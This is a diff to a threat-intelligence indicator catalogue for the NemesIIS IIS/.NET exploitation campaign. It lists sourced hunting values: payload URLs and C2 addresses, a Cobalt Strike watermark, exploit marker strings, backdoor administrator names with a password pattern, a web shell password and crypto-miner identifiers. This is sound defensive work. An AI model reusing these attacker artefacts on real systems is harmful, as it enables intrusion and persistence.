 type: http_header · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 - [Lupovis](https://www.lupovis.io/blog/nemesiis-sorry-ransomware-loader); first reported 2026-12-13; report date 2026-12-13; roles: other; first-hand, confidence high; Lupovis sensor network (exploit requests its sensors received; Lupovis did not fetch the payloads): name of the random request header that carried the payload URL hxxp://198.211.104[.]54/data.js in the run from 198.211.104[.]54 against an IIS sensor. Lupovis says the name is six random letters that change every run, so it serves retro-hunting, not new runs.; first seen 2026-12-12T04:51Z
+
+### `X-VulTriggered`
+
+type: http_header
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry): header name referenced in the payload of one tool that read both the machine-key configuration and the runtime's auto-generated key material from inside `w3wp.exe`, starting no process. Acronis does not say whether the header travels in requests or responses.
 
 ### `X-XPRKPD`
 
@@ -2385,6 +2756,12 @@ type: user_agent
 type: user_agent
 
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-11; report date 2026-12-11; roles: marker; first-hand, confidence medium; Rapid7 IOC list, under "User Agents" (added 2026-12-11; vantage not stated): Rapid7 does not say which requests or addresses sent it. A self-named NemesIIS tool, which may be shared or public (our note).
+
+### `curl/8.5.0`
+
+type: user_agent · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence low; Acronis (endpoint telemetry): user agent of the Filebin script downloads (Field Effect reports the same `iwr -UserAgent 'curl/8.5.0'`). The genuine curl 8.5.0 user agent, legitimate on its own (our note); part of C-14, left untagged.
 
 ### `nemesiis-cve-2026-142748-c/1.0`
 
@@ -2664,25 +3041,51 @@ type: other · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (
 
 type: other · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: c2; first-hand, confidence high; Rapid7 beacon configuration (sample analysis): `GET URI` of the Cobalt Strike beacon to 38.33.137[.]165; type other because it is a URL path.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: c2; first-hand, confidence high; Rapid7 beacon configuration (sample analysis): `GET URI` of the Cobalt Strike beacon to 38.33.137[.]165; type other because it is a URL path.; SAME-EVENT?: Acronis (via Rapid7) (Acronis repeats this value after crediting Rapid7, our reading, so not a second sighting)
+- [Acronis (via Rapid7)](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; relayed, confidence medium; Acronis text: an example of the beacon's "Swagger-themed URIs". Acronis does not say it analysed the beacon: the Swagger URIs and license ID follow its credit to Rapid7 for identifying the payload and match Rapid7's beacon configuration, so we read them as relayed from Rapid7 (our reading). Type other because it is a URL path.; SAME-EVENT?: Rapid7 (Acronis relays Rapid7's beacon analysis, crediting it for the payload, our reading, so the same sample and sightings)
 
 ### `0x9273d0f83E040300d0AF2CCd6e36d80626ee844e`
 
-type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: other · clusters: [C-15](clusters/C-15-1ps1-python-loader.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: crypto_material; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "ETH wallet" of the Python second stage `e4df7b41…` fetched by `1.ps1`; its use is not stated. Type other because it is a blockchain address; spelled with the vendor's mixed case.; ALSO-LINKED: C-02 low — a Python second stage that carries an Ethereum contract and wallet, like the EtherHiding Python backdoor Huntress describes (technique only; Huntress publishes no contract or hash)
 
 ### `0xe2204a0869ace9db931fb79730ae9fa867a67de8`
 
-type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: other · clusters: [C-15](clusters/C-15-1ps1-python-loader.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: other; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "Contract" of the Python second stage `e4df7b41…` fetched by `1.ps1`; Sophos does not say what it stores (our reading: an Ethereum smart contract, as used to hide a C2 address in EtherHiding). Type other because it is a blockchain address.; ALSO-LINKED: C-02 low — a Python second stage that carries an Ethereum contract and wallet, like the EtherHiding Python backdoor Huntress describes (technique only; Huntress publishes no contract or hash)
+
+### `77eea8ae-87d2-48e6-a62e-d1b68f9c6d96`
+
+type: other · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence high; Acronis (script analysis; IOC table "build ID"): build ID in the infostealer's plaintext configuration. Not the build ID Sophos lists for the Python second stage of `1.ps1` (`aa3e9988-…`). Type other because it is a build identifier.
 
 ### `987654321`
 
 type: other · ⚠ Do not block
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence low; Rapid7 beacon configuration (sample analysis): Cobalt Strike `License ID` (watermark) of the C-09 beacon. A watermark is shared by every beacon built from one license, so it is not specific to this activity (our note).
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence low; Rapid7 beacon configuration (sample analysis): Cobalt Strike `License ID` (watermark) of the C-09 beacon. A watermark is shared by every beacon built from one license, so it is not specific to this activity (our note).; SAME-EVENT?: Acronis (via Rapid7) (Acronis repeats this value after crediting Rapid7, our reading, so not a second sighting)
+- [Acronis (via Rapid7)](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; relayed, confidence low; Acronis text: the beacon's license ID (watermark), "a value widely associated with cracked Cobalt Strike builds" (Acronis). Acronis does not say it analysed the beacon: the Swagger URIs and license ID follow its credit to Rapid7 for identifying the payload and match Rapid7's beacon configuration, so we read them as relayed from Rapid7 (our reading). Shared by every beacon built from one license, so not specific to this activity (our note).; SAME-EVENT?: Rapid7 (Acronis relays Rapid7's beacon analysis, crediting it for the payload, our reading, so the same sample and sightings)
+
+### `<# Validate cluster node certificate chain #>`
+
+type: other · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium) · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence high; Acronis (endpoint telemetry): PowerShell block comment that the encoded command of the Validate loader decodes to, followed by a character array offset by 172; Acronis names the cluster after it. A literal string, not a placeholder. Type other because it is a script string.; first seen 2026-12-09
+
+### `ARTEX-P5-DONE`
+
+type: other · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence high; Acronis (endpoint telemetry: installer output returned through the exploit): final status line of the WinWatchdog installer, after machine-readable lines `ARTEX-P5-RUN|<key>|OK` (or `FAIL`), `ARTEX-P5-LNK|OK`, `ARTEX-P5-FILE|True`, `ARTEX-P5-SIZE|<bytes>` and `ARTEX-P5-PROC|<pid>|<name>|<path>`, which Acronis says "suggests" an automated operator reads the results. Acronis found no link to the open-source ARTEX platform on GitHub beyond the name and treats the prefix as an unexplained string chosen by the operator. Type other because it is an output string.
+
+### `ENDNMSS`
+
+type: other · clusters: [C-08](clusters/C-08-endnmss-webshell-toolset.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis IOC table: listed among the nms "tool markers" (C-11) without saying where it appeared. Field Effect reports the same string first-hand as the end marker of the `%TEMP%\o` output format that defines the C-08 web shell toolset, so a match ties to C-08 first (our reading). Type other because it is a marker string.; ALSO-LINKED: C-11 medium — Acronis lists it among the nms tool markers; the nms recon Acronis describes writes `nms<digits>.txt` instead, so the two activities are only possibly related (low, see C-11 and C-08)
 
 ### `MoneroOcean`
 
@@ -2691,11 +3094,17 @@ type: other · ⚠ Do not block
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: mining_pool; first-hand, confidence low; Huntress (victim telemetry): public Monero mining pool that the `nm-helper.exe` miner pointed at; type other because it is a pool name. A public service, not attacker infrastructure; part of the C-05 activity, left untagged because it is generic.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one)
 - [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: mining_pool; relayed, confidence low; Field Effect relays unnamed researchers (Update 4 and IOC table; vantage not stated) in wording that matches Huntress's report (our reading): public Monero mining pool of the Stratum relay; Field Effect also found the pool in the Variant D payload. Type other because it is a pool name. A public service; part of the C-05 activity, left untagged because it is generic.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one)
 
+### `NEMESIIS-CMD-BEGIN`
+
+type: other
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry; hunting list "Exploit marker strings in command lines or output", "Useful but incomplete, since several operators removed them"): one of "the marker strings the public exploit wraps around commands", in Acronis's words. Type other because it is a marker string.; VARIANT: `NEMESIIS-CMD-BEGIN-<8hex>` (Sophos; the same begin marker with its suffix, our reading)
+
 ### `NEMESIIS-CMD-BEGIN-<8hex>`
 
 type: other · ⚠ pattern, not a literal value
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): begin marker around Base64-encoded PowerShell commands, paired with `NEMESIIS-CMD-END-<8hex>-<digits>`. Vendor spelling `NEMESIIS-CMD-BEGIN-<8 hex characters>`. Type other because it is a marker string.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): begin marker around Base64-encoded PowerShell commands, paired with `NEMESIIS-CMD-END-<8hex>-<digits>`. Vendor spelling `NEMESIIS-CMD-BEGIN-<8 hex characters>`. Type other because it is a marker string.; VARIANT: `NEMESIIS-CMD-BEGIN` (Acronis; the begin marker without its suffix, our reading)
 
 ### `NEMESIIS-CMD-END-<8hex>-<digits>`
 
@@ -2705,9 +3114,10 @@ type: other · ⚠ pattern, not a literal value
 
 ### `NEMESIIS-END`
 
-type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: other
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): completion marker paired with the fixed output file `o`; the payload commands appended it in lower case (`nemesiis-end`). Type other because it is a marker string. The C-07 wrapper's end marker.; VARIANT: `nemesiis-end` (Sophos, report text; the same marker in lower case, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): completion marker paired with the fixed output file `o`; the payload commands appended it in lower case (`nemesiis-end`). Type other because it is a marker string. The end marker of the `NEMESIIS-END` output wrapper.; VARIANT: `nemesiis-end` (Sophos, report text; the same marker in lower case, our reading)
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry; hunting list "Exploit marker strings in command lines or output", "Useful but incomplete, since several operators removed them"): one of "the marker strings the public exploit wraps around commands", in Acronis's words; Acronis says that by the evening of 2026-12-09 operators were breaking up the markers or dropping them. Type other because it is a marker string.; VARIANT: `nemesiis-end` (Sophos, report text; the same marker in lower case, our reading)
 
 ### `NEMESIIS-RCE:<8alnum>-<any>`
 
@@ -2715,17 +3125,35 @@ type: other · ⚠ pattern, not a literal value
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): execution marker followed by an identifier and the host name, which Sophos says matches the output of at least one public PoC. Vendor spelling `NEMESIIS-RCE:<8-character identifier>-<hostname>` (character set not given). Type other because it is a marker string. A public PoC's marker: a match means the PoC, not one actor.
 
+### `NEMESIIS-^CHK`
+
+type: other
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry): a broken-up exploit marker; Acronis says that by the evening of 2026-12-09 operators were breaking up the public exploit's markers or dropping them, so marker searches alone miss many cases. The `^` is the `cmd.exe` escape character (our note). Type other because it is a marker string.
+
+### `NEMESIIS<5alnum>0<digits>`
+
+type: other · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry): one of "the marker strings the public exploit wraps around commands", in Acronis's words; its hunting list gives the prefix `echo NEMESIIS`. Vendor spelling `echo NEMESIIS<5 chars>0N`; that `N` is a digit is our reading. Type other because it is a marker string.; VARIANT: `NEMESIIS<5alnum><digits>` (Sophos; the section markers `00` to `03`, spelled at a different precision, our reading)
+
 ### `NEMESIIS<5alnum><digits>`
 
 type: other · ⚠ pattern, not a literal value
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): the section markers `NEMESIIS<5alnum>00` through `NEMESIIS<5alnum>03` (`<digits>` here) in the most common variant, echoed between discovery commands so the tool can parse the output. Vendor spelling `NEMESIIS<5 random characters>00 through NEMESIIS<5 random characters>03`; Figure 1 (image-read) shows the same form. Type other because it is a marker string.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): the section markers `NEMESIIS<5alnum>00` through `NEMESIIS<5alnum>03` (`<digits>` here) in the most common variant, echoed between discovery commands so the tool can parse the output. Vendor spelling `NEMESIIS<5 random characters>00 through NEMESIIS<5 random characters>03`; Figure 1 (image-read) shows the same form. Type other because it is a marker string.; VARIANT: `NEMESIIS<5alnum>0<digits>` (Acronis; the same section markers at a different precision, our reading)
 
 ### `NEMESIISEND9F3A`
 
 type: other
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence high; Sophos (customer telemetry; Table 1, output files and markers that "may be useful for threat hunting"; the 2026-12-09 version also called generated names and markers random and "not useful indicators"): fixed completion marker of the `nem_<8hex>.txt` variant. Type other because it is a marker string.
+
+### `NEM_C2`
+
+type: other · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "tool markers"): environment variable used by `nemesis_collect.ps1` (its value is not given). Type other because it is a variable name.; first seen 2026-12-10
 
 ### `WindowsUpgrade.Upgrade`
 
@@ -2753,21 +3181,57 @@ type: other
 
 ### `aa3e9988-5b7b-4f72-89ee-ae797b369ba1`
 
-type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: other · clusters: [C-15](clusters/C-15-1ps1-python-loader.md) (medium)
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: marker; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "Build ID" of the Python second stage `e4df7b41…` fetched by `1.ps1`. Type other because it is a build identifier.; ALSO-LINKED: C-02 low — a Python second stage that carries an Ethereum contract and wallet, like the EtherHiding Python backdoor Huntress describes (technique only; Huntress publishes no contract or hash)
 
 ### `nemesiis-end`
 
-type: other · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: other
 
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: marker; first-hand, confidence medium; Sophos (customer telemetry; report text): string each payload command appended to its output file `o` in the temporary folder; Table 1 spells it `NEMESIIS-END`. Type other because it is a marker string.; VARIANT: `NEMESIIS-END` (Sophos, Table 1; the same marker in upper case, our reading)
+
+### `nmOps7k2x`
+
+type: other
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence high; Acronis (endpoint telemetry): web shell password found in `_vti_<hex>.aspx` shells. Acronis says the shells, and earlier requests from an app pool to the cloud metadata service, "may belong" to the nms cluster (C-11), and that it has confirmed neither link. Type other because it is a password string.
+
+### `nms-6f2a91c4`
+
+type: other · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence high; Acronis (endpoint telemetry; IOC table "tool markers"): token in `nemesis_collect.ps1`. Type other because it is a tool token.; first seen 2026-12-10
 
 ### `nmsadm`
 
 type: other · ⚠ Do not block
 
 - [Unit 42](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/); first reported 2026-12-13; report date 2026-12-13; roles: persistence; first-hand, confidence low; Unit 42 (honeypot: its unpatched Exchange server, 2026-12-12): hidden local administrator account created by an automated attack using what Unit 42 calls "nms" tooling, which also enabled RDP and a WinRM listener; type other because it is a local account name. Unit 42 says the account was never used because RDP and WinRM were not reachable from the internet. A short name that legitimate administration software could also use (our note), so generic: match it only with other activity.; first seen 2026-12-12
+
+### `nz-%COMPUTERNAME%`
+
+type: other · clusters: [C-13](clusters/C-13-wx-hta-miner.md) (medium) · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: marker; first-hand, confidence medium; Acronis (endpoint telemetry): XMRig rig ID of the wx operator, active from 11:20 UTC on 2026-12-10 (Acronis clustering confidence: high; ours: medium); `%COMPUTERNAME%` is the victim's computer name. Type other because it is a rig ID.; first seen 2026-12-10
+
+### `suFvKXWtWck`
+
+type: other · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence high; Acronis (script analysis; IOC table "Run value"): name of the Run value the infostealer adds (hive not stated). Type other because only the value name is given.
+
+### `svc32`
+
+type: other · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence low; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count); IOC table "backdoor administrators": account another operator created wherever the app pool was already privileged. A short name that legitimate software could use (our note), so generic. Type other because it is a local account name.
+
+### `svc_iis<6hex>`
+
+type: other · ⚠ pattern, not a literal value
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: persistence; first-hand, confidence medium; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count); IOC table "backdoor administrators": administrator accounts created by an operator that first loaded GodPotato from GitHub into memory to reach SYSTEM through the app pool's impersonation privilege; the password pattern was `Sv!c2026<same hex>`. Vendor spelling `svc_iis<6 hex>`. Type other because it is a local account name.
 
 ### `zyoIIB4x7Ucv3a3yfYkWSg==`
 
